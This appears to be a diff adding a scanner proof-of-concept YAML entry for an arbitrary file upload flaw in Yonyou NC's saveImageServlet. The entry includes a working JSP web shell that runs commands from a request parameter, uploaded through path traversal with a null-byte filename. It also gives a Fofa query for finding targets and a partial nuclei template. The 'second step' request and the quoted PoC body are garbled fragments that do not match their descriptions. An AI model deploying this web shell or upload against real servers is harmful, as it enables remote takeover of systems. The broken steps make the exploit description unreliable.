@@ -1,0 +1,107 @@
+Id:
+VulnIde: 'vuln-Tss-0533-2'
+Name: '用友-NC-saveImageServlet任意文件上传(XVE-2024-7471)'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: POST
+    Url: '/portal/pt/servlet/saveImageServlet/doPost?pageId=login&filename=../rce.jsp%00'
+    Headers: |-
+      Content-Type: application/octet-stream
+    PostData: |-
+      <% java.io.InputStream in = Runtime.getRuntime().exec(request.getParameter("cmd")).getInputStream();int a = -1;byte[] b = new byte[2048];out.print("<pre>");while((a=in.read(b))!=-1){out.println(new String(b,0,a));}out.print("</pre>");new java.io.File(application.getRealPath(request.getServletPath())).delete();%>
+    Remark: '第一步：把脚本/文件写进 Web 目录（写请求，语料原文）'
+  - Method: POST
+    Url: '/portal/pt/servlet/saveImageServlet/doPost?pageId=login&filename=../rce.jsp%00'
+    Headers: |-
+      Content-Type: application/octet-stream
+    PostData: |-
+      ");while((a=in.read(b))!=-1){out.println(new String(b,0,a));}out.print("
+      ");new java.io.File(application.getRealPath(request.getServletPath())).delete();%>
+    Remark: '第二步：访问刚写入的文件，检查脚本是否真的生效（判定只看这一步的响应）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=
+      gid=
+      root:x:0:0
+      www-data
+      nobody:
+      PHP Version
+      php.ini
+      allow_url_fopen
+      nt authority
+      volume serial number
+TestDepth: single-domain
+Verification: unverified
+Confidence: 70
+Author: TestSecScan
+CweId: 'CWE-434'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】用友-NC-saveImageServlet 任意文件上传(XVE-2024-7471)
+
+  漏洞描述
+
+  用友NC saveImageServlet 任意文件上传(XVE-2024-7471),攻击者可通过此漏洞上传恶意脚本文件，对服务器的正常运行造成安全威胁！
+
+  漏洞复现
+
+  1、Fofa
+
+  app="用友-UFIDA-NC"
+
+  poc
+
+  POST /portal/pt/servlet/saveImageServlet/doPost?pageId=login&filename=../rce.jsp%00 HTTP/1.1
+  Host: your-ip
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/83.0.4103.116 Safari/537.36
+  Content-Type: application/octet-stream
+
+  ");while((a=in.read(b))!=-1){out.println(new String(b,0,a));}out.print("
+  ");new java.io.File(application.getRealPath(request.getServletPath())).delete();%>
+
+  验证url
+
+  /portal/processxml/上传文件名
+
+  nuclei
+
+  id: yonyou-nc-saveImageServlet-upload-file
+  info:
+  name: yonyou-nc-saveImageServlet-upload-file
+  author: xxxx
+  severity: high
+
+  http:
+  - method: POST
+  path:
+  - "{{BaseURL}}/portal/pt/servlet/saveImageServlet/doPost?pageId=login&filename=..\\..\\..\\..\\webapps\\nc_web\\{{randstr_1}}.jsp%00"
+  headers:
+  Cookie: LA_K1=langid
+  serverEnable: localserver
+  Accept-Encoding: gzip, x-gzip, deflate
+  Content-Length: 27
+  Content-Type: application/octet-stream
+  Content-Encoding: UTF_8
+  Connection: keep-alive
+  User-Agent: Apache-HttpClient/5.2.1 (Java/1.8.0_202)
+  body
+  【判定依据（两步证据）】第一步把脚本/文件写进 Web 目录（文件名 `rce.jsp`），**第二步访问同一个文件**并检查响应里是否出现脚本生效/命令输出的特征（`uid=`/`gid=`/`PHP Version` 等）——只有第二步命中才说明写进去的东西真能执行，第一步返回成功并不等于可利用。
+  【副作用】会在目标上留下一个我们写入的文件（语料原文如此）；如需更保守，请把第一步的载荷换成只写一个无害标记文件。
+  【已知边界】第二步路径按语料原文；目标把上传目录设为不可解析时不命中。
+  【语料来源】xsssql（xsssql/aid-7075）
+Solution: |-
+  上传/写入接口必须鉴权，并做白名单后缀 + Content-Type 双重校验；文件重命名后存到 Web 根目录之外；禁用上传目录的脚本解析（如 Nginx `location ^~ /uploads { }` 不转发给后端）。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://www.yuque.com/lemonlove7/wiki/izu9km8v4wuofkts'
+PocType: yaml
+PocNum: 2
+Hash: ""
